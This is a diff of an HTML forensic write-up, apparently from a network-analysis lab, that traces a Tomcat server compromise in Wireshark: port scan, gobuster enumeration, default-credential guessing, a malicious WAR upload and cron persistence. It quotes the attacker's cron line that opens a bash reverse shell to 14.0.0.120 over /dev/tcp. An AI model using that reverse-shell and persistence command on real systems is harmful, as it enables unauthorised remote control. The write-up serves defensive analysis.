@@ -147,11 +147,11 @@
         <h3><span class="flag-chip">Flag 1</span> Who is talking?</h3>
         <span class="use-anchor" id="use-wireshark-statistics-conversations"></span><p><strong>Statistics → Conversations → IPv4:</strong> one external address, <strong>14.0.0.120</strong>, accounts for 19,607 of 21,070 packets, all with the web server 10.0.0.112. <strong>Statistics → Endpoints</strong> with GeoIP places it in China – where the traffic came from, not necessarily where the attacker is.</p>
         <div class="evidence">
-          <img src="images/tomcat-takeover/01-conversations.jpg" alt="Wireshark Conversations, IPv4: 14.0.0.120 and 10.0.0.112 exchange 19,607 packets" loading="lazy">
+          <img width="1600" height="968" src="images/tomcat-takeover/01-conversations.jpg" alt="Wireshark Conversations, IPv4: 14.0.0.120 and 10.0.0.112 exchange 19,607 packets" loading="lazy">
           <p class="diagram-caption">Conversations: one external address dominates the capture.</p>
         </div>
         <div class="evidence">
-          <img src="images/tomcat-takeover/02-endpoints-geoip.jpg" alt="Wireshark Endpoints with GeoIP: 14.0.0.120 located in China" loading="lazy">
+          <img width="1600" height="968" src="images/tomcat-takeover/02-endpoints-geoip.jpg" alt="Wireshark Endpoints with GeoIP: 14.0.0.120 located in China" loading="lazy">
           <p class="diagram-caption">Endpoints with GeoIP enabled.</p>
         </div>
         <a class="back-to-timeline" href="#timeline">↑ Timeline</a>
@@ -162,7 +162,7 @@
         <span class="use-anchor" id="use-wireshark-syn-scan"></span><pre class="code-block" tabindex="0"><code>tcp.flags == 0x002</code></pre>
         <p>SYN-only packets show 14.0.0.120 probing 9,426 distinct ports in about 5 minutes. The server answered SYN/ACK on 3: 22, 8009 and <strong>8080</strong>. Every later step targets 8080.</p>
         <div class="evidence">
-          <img src="images/tomcat-takeover/03-syn-scan.jpg" alt="SYN-only packets from 14.0.0.120 to 10.0.0.112 across many ports" loading="lazy">
+          <img width="1600" height="771" src="images/tomcat-takeover/03-syn-scan.jpg" alt="SYN-only packets from 14.0.0.120 to 10.0.0.112 across many ports" loading="lazy">
           <p class="diagram-caption">SYN-only packets from the scanner.</p>
         </div>
         <a class="back-to-timeline" href="#timeline">↑ Timeline</a>
@@ -173,7 +173,7 @@
         <pre class="code-block" tabindex="0"><code>ip.addr == 14.0.0.120 &amp;&amp; ip.addr == 10.0.0.112 &amp;&amp; http</code></pre>
         <p>81 requests in about 0.1 s carry <code>User-Agent: gobuster/3.6</code>, a directory brute-forcing tool. It found the Tomcat Manager at <strong>/manager</strong>.</p>
         <div class="evidence">
-          <img src="images/tomcat-takeover/04-gobuster.jpg" alt="HTTP request with User-Agent gobuster/3.6" loading="lazy">
+          <img width="1600" height="1201" src="images/tomcat-takeover/04-gobuster.jpg" alt="HTTP request with User-Agent gobuster/3.6" loading="lazy">
           <p class="diagram-caption">The gobuster User-Agent in the request headers.</p>
         </div>
         <a class="back-to-timeline" href="#timeline">↑ Timeline</a>
@@ -184,7 +184,7 @@
         <span class="use-anchor" id="use-wireshark-http-authorization"></span><pre class="code-block" tabindex="0"><code>ip.addr == 14.0.0.120 &amp;&amp; http.authorization</code></pre>
         <p>HTTP Basic authentication is Base64, not encryption, and Wireshark decodes it. 6 pairs in about 18 s: admin:admin, tomcat:tomcat, admin with an empty password, admin:s3cr3t, tomcat:s3cr3t and finally <strong>admin:tomcat</strong>, which succeeded.</p>
         <div class="evidence">
-          <img src="images/tomcat-takeover/05-credentials.jpg" alt="HTTP Basic authorization decoded to admin:tomcat on the upload request" loading="lazy">
+          <img width="1600" height="1201" src="images/tomcat-takeover/05-credentials.jpg" alt="HTTP Basic authorization decoded to admin:tomcat on the upload request" loading="lazy">
           <p class="diagram-caption">Basic credentials decoded on the upload request.</p>
         </div>
         <a class="back-to-timeline" href="#timeline">↑ Timeline</a>
@@ -194,7 +194,7 @@
         <h3><span class="flag-chip">Flag 5</span> Malicious WAR upload</h3>
         <p>Right-click the POST to <code>/manager/html/upload</code> → <strong>Follow → HTTP Stream</strong>. The form field <code>deployWar</code> carries <strong>JXQOZY.war</strong>, a ZIP archive containing a JSP page, <code>rzpmxxmm.jsp</code>. The User-Agent changed from gobuster to Firefox: automation gave way to hands-on work in a browser.</p>
         <div class="evidence">
-          <img src="images/tomcat-takeover/06-war-upload.jpg" alt="Follow HTTP Stream showing the deployWar form field with filename JXQOZY.war" loading="lazy">
+          <img width="1600" height="1561" src="images/tomcat-takeover/06-war-upload.jpg" alt="Follow HTTP Stream showing the deployWar form field with filename JXQOZY.war" loading="lazy">
           <p class="diagram-caption">The WAR file in the upload request.</p>
         </div>
         <a class="back-to-timeline" href="#timeline">↑ Timeline</a>
@@ -205,7 +205,7 @@
         <pre class="code-block" tabindex="0"><code>ip.src == 10.0.0.112 &amp;&amp; tcp.flags.syn == 1 &amp;&amp; tcp.flags.ack == 0</code></pre>
         <p>A web server should accept connections, not open them to the internet. 0.13 s after the attacker requested <code>/JXQOZY/</code>, the server connected out to 14.0.0.120 on <strong>port 80</strong>, and later on 443. Both look like normal web traffic to an egress firewall.</p>
         <div class="evidence">
-          <img src="images/tomcat-takeover/07-outbound-syn.jpg" alt="Server-initiated SYN packets from 10.0.0.112 to 14.0.0.120 on ports 80 and 443" loading="lazy">
+          <img width="1600" height="1201" src="images/tomcat-takeover/07-outbound-syn.jpg" alt="Server-initiated SYN packets from 10.0.0.112 to 14.0.0.120 on ports 80 and 443" loading="lazy">
           <p class="diagram-caption">The server opening connections to the attacker.</p>
         </div>
         <a class="back-to-timeline" href="#timeline">↑ Timeline</a>
@@ -220,12 +220,12 @@ echo "* * * * * /bin/bash -c 'bash -i &gt;&amp; /dev/tcp/14.0.0.120/443 0&gt;&am
 crontab -i cron
 crontab -l</code></pre>
         <div class="evidence">
-          <img src="images/tomcat-takeover/08-shell-commands.jpg" alt="TCP stream 9461: attacker commands installing the cron job" loading="lazy">
+          <img width="1600" height="1304" src="images/tomcat-takeover/08-shell-commands.jpg" alt="TCP stream 9461: attacker commands installing the cron job" loading="lazy">
           <p class="diagram-caption">The attacker installing the cron job.</p>
         </div>
         <p><code>tcp.stream eq 9463</code>, about 157 s later, is the cron job firing: a new root shell calling back to 443 with no attacker action. That stream proves the persistence works.</p>
         <div class="evidence">
-          <img src="images/tomcat-takeover/09-cron-callback.jpg" alt="TCP stream 9463: a root shell from the cron callback" loading="lazy">
+          <img width="1600" height="1304" src="images/tomcat-takeover/09-cron-callback.jpg" alt="TCP stream 9463: a root shell from the cron callback" loading="lazy">
           <p class="diagram-caption">The cron callback delivering a root shell.</p>
         </div>
         <a class="back-to-timeline" href="#timeline">↑ Timeline</a>
